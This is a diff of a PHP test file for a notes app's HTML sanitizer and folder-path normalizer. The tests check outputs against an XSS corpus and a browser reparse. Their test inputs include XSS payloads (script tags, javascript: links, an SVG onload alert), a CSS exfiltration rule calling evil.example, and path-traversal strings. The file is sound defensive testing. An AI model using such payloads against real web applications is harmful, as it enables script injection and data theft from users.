@@ -9,10 +9,12 @@ require $lib . '/Vendor/Parsedown.php';
 require $lib . '/Online/SyncItem.php';
 require $lib . '/Online/Sanitizer.php';
 require $lib . '/Online/Renderer.php';
+require $lib . '/Service/OnlineSettings.php';
 
 use OCA\Note4All\Online\Renderer;
 use OCA\Note4All\Online\Sanitizer;
 use OCA\Note4All\Online\SyncItem;
+use OCA\Note4All\Service\OnlineSettings;
 
 $fail = 0;
 $n = 0;
@@ -187,6 +189,152 @@ $out = $s->clean('a &lt;script&gt; b');
 eq('escaped text stays escaped', 'a &lt;script&gt; b', $out);
 $out = $s->clean('<p>ü € 日本</p>');
 eq('utf-8 kept', '<p>ü € 日本</p>', $out);
+
+
+// ---- XSS corpus (tests/online/xss-corpus.txt): invariants of the output, for HTML notes and Markdown notes ----
+// Output = what the browser gets inside <article>. Allowed: the element and attribute allowlist of the Sanitizer; links
+// only http(s), mailto, #anchor, the online view's note link and the attachment endpoint, every new-tab link with
+// noopener + noreferrer; images only from the attachment endpoint or inline raster data: URLs; no style, no event
+// handler, no SVG/MathML, nothing that loads from outside; cleaning the output again changes nothing (fixed point,
+// so no mutation XSS through a second parse).
+$ALLOWED_ATTR = ['href', 'target', 'rel', 'src', 'alt', 'width', 'height', 'title', 'lang', 'dir', 'type', 'checked',
+	'disabled', 'colspan', 'rowspan', 'start', 'open', 'class'];
+$HREF = '#^(https?://[^\s"<>]+|mailto:[^\s"<>]+|\#[A-Za-z0-9_-]+|/online/\#note=[0-9a-f]{32}|/res/[0-9a-f]{32})\z#';
+$SRC = '#^(/res/[0-9a-f]{32}|data:image/(png|jpeg|gif|webp);base64,[A-Za-z0-9+/=]+)\z#';
+function invariants(string $out, array $allowedAttr, string $href, string $src): array {
+	$bad = [];
+	if (preg_match('#<\s*/?\s*(script|style|svg|math|iframe|frame|object|embed|applet|link|meta|base|form|button|textarea|select|video|audio|source|track|picture|template|noscript|title|xmp|plaintext|listing|dialog|marquee|image|isindex)\b#i', $out, $m)) {
+		$bad[] = 'element ' . $m[1];
+	}
+	// Every tag of the output (the Sanitizer writes them in one fixed form: <name attr="value" flag>).
+	preg_match_all('#<([a-z0-9]+)((?:\s+[a-z-]+(?:="[^"]*")?)*)\s*/?>#', $out, $tags, PREG_SET_ORDER);
+	$open = substr_count($out, '<') - substr_count($out, '</');
+	if (count($tags) !== $open) {
+		$bad[] = 'unparsed tag (' . count($tags) . ' of ' . $open . ')';
+	}
+	foreach ($tags as $t) {
+		preg_match_all('#\s+([a-z-]+)(?:="([^"]*)")?#', $t[2], $attrs, PREG_SET_ORDER);
+		$a = [];
+		foreach ($attrs as $x) {
+			$a[$x[1]] = html_entity_decode($x[2] ?? '', ENT_QUOTES | ENT_HTML5, 'UTF-8');
+		}
+		foreach ($a as $k => $v) {
+			if (!in_array($k, $allowedAttr, true)) {
+				$bad[] = "attribute $k on {$t[1]}";
+			}
+			if (preg_match('#(java|vb)script:|data:text|data:image/svg|expression\(|\burl\(#i', preg_replace('/[\x00-\x20]/', '', $v))) {
+				$bad[] = "active value in $k: $v";
+			}
+		}
+		if (isset($a['href']) && !preg_match($href, $a['href'])) {
+			$bad[] = 'href ' . $a['href'];
+		}
+		if (isset($a['src']) && ($t[1] !== 'img' || !preg_match($src, $a['src']))) {
+			$bad[] = 'src ' . $a['src'];
+		}
+		if (($a['target'] ?? '') === '_blank' && !preg_match('#\bnoopener\b.*\bnoreferrer\b#', $a['rel'] ?? '')) {
+			$bad[] = 'new tab without noopener noreferrer';
+		}
+		if (isset($a['target']) && !in_array($a['target'], ['_blank', '_top'], true)) {
+			$bad[] = 'target ' . $a['target'];
+		}
+		if (isset($a['class']) && $a['class'] !== 'n4a-external') {
+			$bad[] = 'class ' . $a['class'];
+		}
+		if ($t[1] === 'input' && (($a['type'] ?? '') !== 'checkbox' || !array_key_exists('disabled', $a))) {
+			$bad[] = 'input not a disabled checkbox';
+		}
+	}
+	return $bad;
+}
+// What a browser builds from the output, written back in the Sanitizer's form (all elements and attributes kept):
+// equal to the output = the browser sees exactly the tree the Sanitizer wrote (no mutation through re-parsing).
+function reparse(string $html): string {
+	if (class_exists(\Dom\HTMLDocument::class)) {
+		$doc = \Dom\HTMLDocument::createFromString('<!DOCTYPE html><html><head><meta charset="utf-8"></head><body>' . $html, LIBXML_NOERROR, 'UTF-8');
+		$body = $doc->body;
+	} else {
+		$doc = new \DOMDocument();
+		$prev = libxml_use_internal_errors(true);
+		$doc->loadHTML('<html><head><meta http-equiv="Content-Type" content="text/html; charset=utf-8"></head><body>' . $html . '</body></html>', LIBXML_NONET);
+		libxml_clear_errors();
+		libxml_use_internal_errors($prev);
+		$body = $doc->getElementsByTagName('body')->item(0);
+	}
+	$walk = function ($node) use (&$walk): string {
+		$o = '';
+		foreach ($node->childNodes as $c) {
+			if ($c->nodeType === XML_TEXT_NODE) {
+				$o .= Sanitizer::e((string)$c->textContent);
+			} elseif ($c->nodeType === XML_ELEMENT_NODE) {
+				$name = strtolower((string)$c->localName);
+				$o .= '<' . $name;
+				foreach ($c->attributes as $a) {
+					$an = strtolower((string)$a->name);
+					$av = (string)$a->value;
+					$o .= ' ' . $an . ($av === '' || $av === $an ? '' : '="' . Sanitizer::e($av) . '"'); // libxml: disabled="disabled"
+				}
+				$o .= '>';
+				if (!in_array($name, ['br', 'hr', 'img', 'col', 'input', 'wbr'], true)) {
+					$o .= $walk($c) . '</' . $name . '>';
+				}
+			} else {
+				$o .= '<!--other-->';
+			}
+		}
+		return $o;
+	};
+	return $body === null ? '' : $walk($body);
+}
+$corpus = array_values(array_filter(array_map('rtrim', file(__DIR__ . '/xss-corpus.txt')), fn ($l) => $l !== '' && $l[0] !== '#'));
+check('xss corpus has over 100 inputs', count($corpus) > 100, (string)count($corpus));
+$renderer = new Renderer($s);
+$cbad = 0;
+foreach ($corpus as $k => $line) {
+	$in = str_replace('\n', "\n", $line);
+	foreach (['html' => $s->clean($in), 'md' => $renderer->body($in, 1)] as $kind => $out) {
+		$bad = invariants($out, $ALLOWED_ATTR, $HREF, $SRC);
+		$again = reparse($out);
+		if ($again !== $out) {
+			$bad[] = 'the browser parses something else: ' . $again;
+		}
+		if ($bad) {
+			$cbad++;
+		}
+		check("xss corpus #$k ($kind) " . substr($line, 0, 50), !$bad, implode('; ', $bad) . ' | ' . substr($out, 0, 300));
+	}
+}
+// The invariant checker itself must catch what it is there for (calibration).
+foreach (['<script>x</script>', '<a href="javascript:x">a</a>', '<img src="https://evil.example/x.png">', '<p style="x">a</p>',
+	'<a href="https://a.example/" target="_blank">a</a>', '<img src="data:image/svg+xml;base64,PHN2Zz4=">', '<p onclick="x">a</p>',
+	'<a href="https://a.example/" target="_self" rel="noopener noreferrer">a</a>', '<input type="text">'] as $evil) {
+	check('invariant checker catches ' . $evil, invariants($evil, $ALLOWED_ATTR, $HREF, $SRC) !== []);
+}
+check('invariant checker passes a clean output', invariants('<p>a <a href="https://a.example/" target="_blank" rel="noopener noreferrer nofollow">b</a> <img src="/res/' . str_repeat('c', 32) . '" alt="x"></p>', $ALLOWED_ATTR, $HREF, $SRC) === []);
+// Specific expectations of the corpus.
+$out = $s->clean('<a href="https://ok.example/" target="_self">x</a>');
+eq('own target replaced by a new tab without opener', '<a href="https://ok.example/" target="_blank" rel="noopener noreferrer nofollow">x</a>', $out);
+$out = $s->clean('<a href="//evil.example/">p</a>');
+eq('protocol-relative link loses its target', 'p', $out);
+$out = $s->clean('<img src="data:image/svg+xml,<svg xmlns=\'http://www.w3.org/2000/svg\' onload=\'alert(1)\'/>">');
+check('SVG data image dropped', !str_contains($out, '<img') && !str_contains($out, 'svg+xml'), $out);
+$out = $s->clean('<a href="joplin://x-callback-url/openNote?id=00000000000000000000000000000000">j</a>');
+eq('joplin: links in notes are not kept (only the page offers them)', 'j', $out);
+$out = $s->clean('<style>input[value^="a"]{background:url(https://evil.example/a)}</style><p>t</p>');
+eq('CSS exfiltration rules dropped with their element', '<p>t</p>', $out);
+$s2 = new Sanitizer(fn ($rid) => '/res/' . $rid, fn ($nid) => '/online/#note=' . $nid, $links, '[Bild: %s]');
+$out = $s2->clean('<img src="https://evil.example/t.png" alt="Logo">');
+check('external image label translatable', str_contains($out, '>[Bild: Logo]</a>'), $out);
+
+// ---- Sync folder setting (OnlineSettings::normalize): only a clean path below the user's files ----
+foreach (['Joplin' => 'Joplin', '/Joplin/' => 'Joplin', 'Documents/Joplin' => 'Documents/Joplin', ' Joplin ' => 'Joplin',
+	'Notizen (alt)/Joplin' => 'Notizen (alt)/Joplin', 'Über/Ä' => 'Über/Ä'] as $in => $want) {
+	eq("folder setting accepts '$in'", $want, OnlineSettings::normalize($in));
+}
+foreach (['', '/', '//', '..', '../x', 'x/..', 'a/../b', './a', 'a/./b', 'a//b', 'a\\b', "a\0b", "a\nb", 'a/ b', str_repeat('x', 251),
+	"\xff\xfe"] as $in) {
+	eq('folder setting refuses ' . json_encode($in, JSON_INVALID_UTF8_SUBSTITUTE), null, OnlineSettings::normalize($in));
+}
 
 // ---- Renderer ----
 $r = new Renderer($s);
